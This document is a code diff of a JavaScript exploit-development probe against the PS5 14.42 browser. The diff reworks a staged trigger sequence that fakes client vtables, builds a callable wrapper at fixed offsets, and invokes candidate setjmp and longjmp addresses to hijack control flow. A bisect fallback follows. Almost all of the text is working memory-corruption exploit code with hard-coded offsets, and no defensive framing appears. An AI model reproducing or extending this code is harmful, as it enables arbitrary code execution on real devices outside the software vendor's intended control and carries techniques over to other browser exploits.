@@ -1,19 +1,26 @@
-// Probe v10: K1 trigger steps for PS5 14.42 (relay, setjmp, longjmp, bisect).
-// Loaded after k1-locate-v7.js and k1-diag-v8.js (attr probe, sync marks,
-// step helpers). Replaces fr_sync_cycle (captures the cycle-5 target FontFace)
-// and fr_scan_got (v6 scan, then k1_run_test). Run 9 (v8) stopped after
-// MEASURE-K1-DIAG-GOT (stage vtable copy, slot7 = time) and run 10 (v9)
-// stopped after K1-SYNC-REACH (stage vtable copy, slot4/slot6 = client ref),
-// so v10 uses only the real fake client vtable (fr_fake_client_vt):
-//   step 1: relay probe. Callable wrapper W (stage g+0x400) has a stage vtable
-//     whose call slot2 is the real client ref (client slot 6). A hit calls
-//     ref(rdi=W) and moves the u32 at W+0x10 from 0x21 to 0x22. No libc call.
-//   step 2: setjmp capture. Call slot2 = candidate setjmp; the jmp_buf is at W.
-//   step 3: longjmp. Call slot2 = candidate longjmp, same kind and same JS
-//     helper as step 2, so it returns to the context saved in step 2.
+// Probe v10: K1 trigger steps for PS5 14.42 (relay, callable, setjmp,
+// longjmp, bisect). Loaded after k1-locate-v7.js and k1-diag-v8.js (attr
+// probe, sync marks, step helpers). Replaces fr_sync_cycle (captures the
+// cycle-5 target FontFace) and fr_scan_got (v6 scan, then k1_run_test).
+// Runs 9 and 10 stopped in steps that used a stage copy of the client
+// vtable, so steps 1-3 use the real fake client vtable (fr_fake_client_vt)
+// and the k1 callable wrapper layout of elnino 14.20/14.22/14.23
+// (W+0 = callable table, W+8 = argument, W+0x10 = function; table slot2 =
+// call-[W+0x10]([W+8]) thunk):
+//   step 1: relay probe. Fake stage vtable with slot2 = real client ref
+//     (client slot 6); ref(rdi=W) moves the u32 at W+0x10 0x21 -> 0x22.
+//     No libc call and no unverified code pointer.
+//   step 1b: callable probe. Uses the candidate callable table (VT-0x3e878,
+//     0x8180 below the observer wrapper vtable, slot0 = empty stub, slot2 =
+//     VT-0x29a9078) and calls clientRef(argObj): argObj+0x10 0x21 -> 0x22.
+//   step 2: setjmp capture. W+8 = jmp_buf at stage g+0x800 (separate from W),
+//     W+0x10 = candidate setjmp.
+//   step 3: longjmp. Same wrapper and trigger kind as step 2, same jmp_buf.
 //   fallback (only if step 1 misses): stage vtable bisect 4A..4E.
-// Each step has a sync mark before the trigger and a sync mark after it; the
-// last K1-SYNC-* or K1-POST-* beacon in the host log names the step that ran.
+// k1_exec calls k1_do_fire at one call site for every step, so the setjmp
+// and longjmp calls use the same JS/C stack chain. Each step has a sync mark
+// before the trigger and after it; the last K1-SYNC-* or K1-POST-* beacon
+// in the host log names the step that ran.
 
 //#region K1 test
 function k1_exec() {
@@ -95,6 +102,7 @@ function k1_exec() {
   if (opOrig > maxOrig) throw new Error('K1_CF_COUNTS');
   let wired = false;
   let relayOk = 0;
+  let callOk = 0;
   let sjOk = 0;
   let sjRip = 0;
   let sjRsp = 0;
@@ -150,34 +158,57 @@ function k1_exec() {
     if (wtestFrom !== 0x3b || wtestTo !== 0x123) throw new Error('K1_WTEST');
     if (tableNow !== graphPtr || opNow !== opOrig || maxNow !== maxOrig) throw new Error('K1_WIRING');
 
-    // 5. Steps (k1-diag-v8.js). W = backing + K1_STAGE_GRAPH + 0x400.
+    // 5. Steps (k1-diag-v8.js). k1_do_fire is called at this one call site
+    // for every step, so the setjmp and longjmp triggers share the same
+    // JS/C stack chain; prepare/finish only touch the stage buffer and logs.
     const diag = k1_diag_make({ stageView, stageRaw, backing, vt, cf: fr_cf });
-
-    // Step 1: relay probe with the real fake client vtable (kind sa: 100% -> 111%).
-    const r1 = diag.relayRef('sa');
-    relayOk = r1.ok ? 1 : 0;
-    if (relayOk) {
-      // Step 2: setjmp capture through the callable (kind display: auto -> swap).
-      const r2 = diag.setjmpTest('display', sjAddr);
-      sjOk = r2.ok ? 1 : 0;
-      sjRip = r2.rip;
-      sjRsp = r2.rsp;
-      sjCw = r2.cw;
-      sjMx = r2.mx;
-      if (sjOk) {
-        // Step 3: longjmp through the callable (kind display: swap -> block).
-        diag.longjmpTest('display', ljAddr);
-        ljTried = 1;
-      } else {
-        fr_log('MEASURE-K1-SKIP', 'longjmp=1|reason=setjmp_not_ok|cycles=' + fr_stage);
+    const steps = [{ op: 'relay', kind: 'sa' }];
+    const dropOps = (from, ops) => {
+      for (let k = steps.length - 1; k > from; k--) {
+        if (ops.indexOf(steps[k].op) >= 0) steps.splice(k, 1);
       }
-    } else {
-      // Fallback: stage vtable bisect (no libc call).
-      diag.probeVt('display', '4A', 0, 0, 0);
-      diag.probeVt('display', '4B', 0, 0, diag.clientDeref);
-      diag.probeVt('ur', '4C', diag.clientRef, 0, 0);
-      diag.probeVt('sa', '4D', 0, diag.clientRef, 0);
-      diag.probeVt('display', '4E', diag.clientRef, diag.clientRef, 0);
+    };
+    for (let si = 0; si < steps.length; si++) {
+      const st = steps[si];
+      diag.prepare(st);
+      const err = k1_do_fire(st.kind);
+      const res = diag.finish(st, err);
+      if (st.op === 'relay') {
+        relayOk = res.ok ? 1 : 0;
+        if (res.ok) {
+          steps.push(
+            { op: 'callable', kind: 'sa' },
+            { op: 'setjmp', kind: 'sa', fn: sjAddr },
+            { op: 'longjmp', kind: 'sa', fn: ljAddr },
+          );
+        } else {
+          steps.push(
+            { op: 'probe', tag: '4A', kind: 'display', s4: 0, s6: 0, s7: 0 },
+            { op: 'probe', tag: '4B', kind: 'display', s4: 0, s6: 0, s7: diag.clientDeref },
+            { op: 'probe', tag: '4C', kind: 'ur', s4: diag.clientRef, s6: 0, s7: 0 },
+            { op: 'probe', tag: '4D', kind: 'sa', s4: 0, s6: diag.clientRef, s7: 0 },
+            { op: 'probe', tag: '4E', kind: 'display', s4: diag.clientRef, s6: diag.clientRef, s7: 0 },
+          );
+        }
+      } else if (st.op === 'callable') {
+        callOk = res.ok ? 1 : 0;
+        if (!res.ok) {
+          dropOps(si, ['setjmp', 'longjmp']);
+          fr_log('MEASURE-K1-SKIP', 'libc=1|reason=callable_not_ok|cycles=' + fr_stage);
+        }
+      } else if (st.op === 'setjmp') {
+        sjOk = res.ok ? 1 : 0;
+        sjRip = res.rip;
+        sjRsp = res.rsp;
+        sjCw = res.cw;
+        sjMx = res.mx;
+        if (!res.ok) {
+          dropOps(si, ['longjmp']);
+          fr_log('MEASURE-K1-SKIP', 'longjmp=1|reason=setjmp_not_ok|cycles=' + fr_stage);
+        }
+      } else if (st.op === 'longjmp') {
+        ljTried = 1;
+      }
     }
   } finally {
     if (wired) {
@@ -191,6 +222,7 @@ function k1_exec() {
   k1_result =
     'cand=' + cand.id +
     '|relayOk=' + relayOk +
+    '|callOk=' + callOk +
     '|sjAddr=' + hex64(sjAddr) +
     '|ljAddr=' + hex64(ljAddr) +
     '|sjOk=' + sjOk +
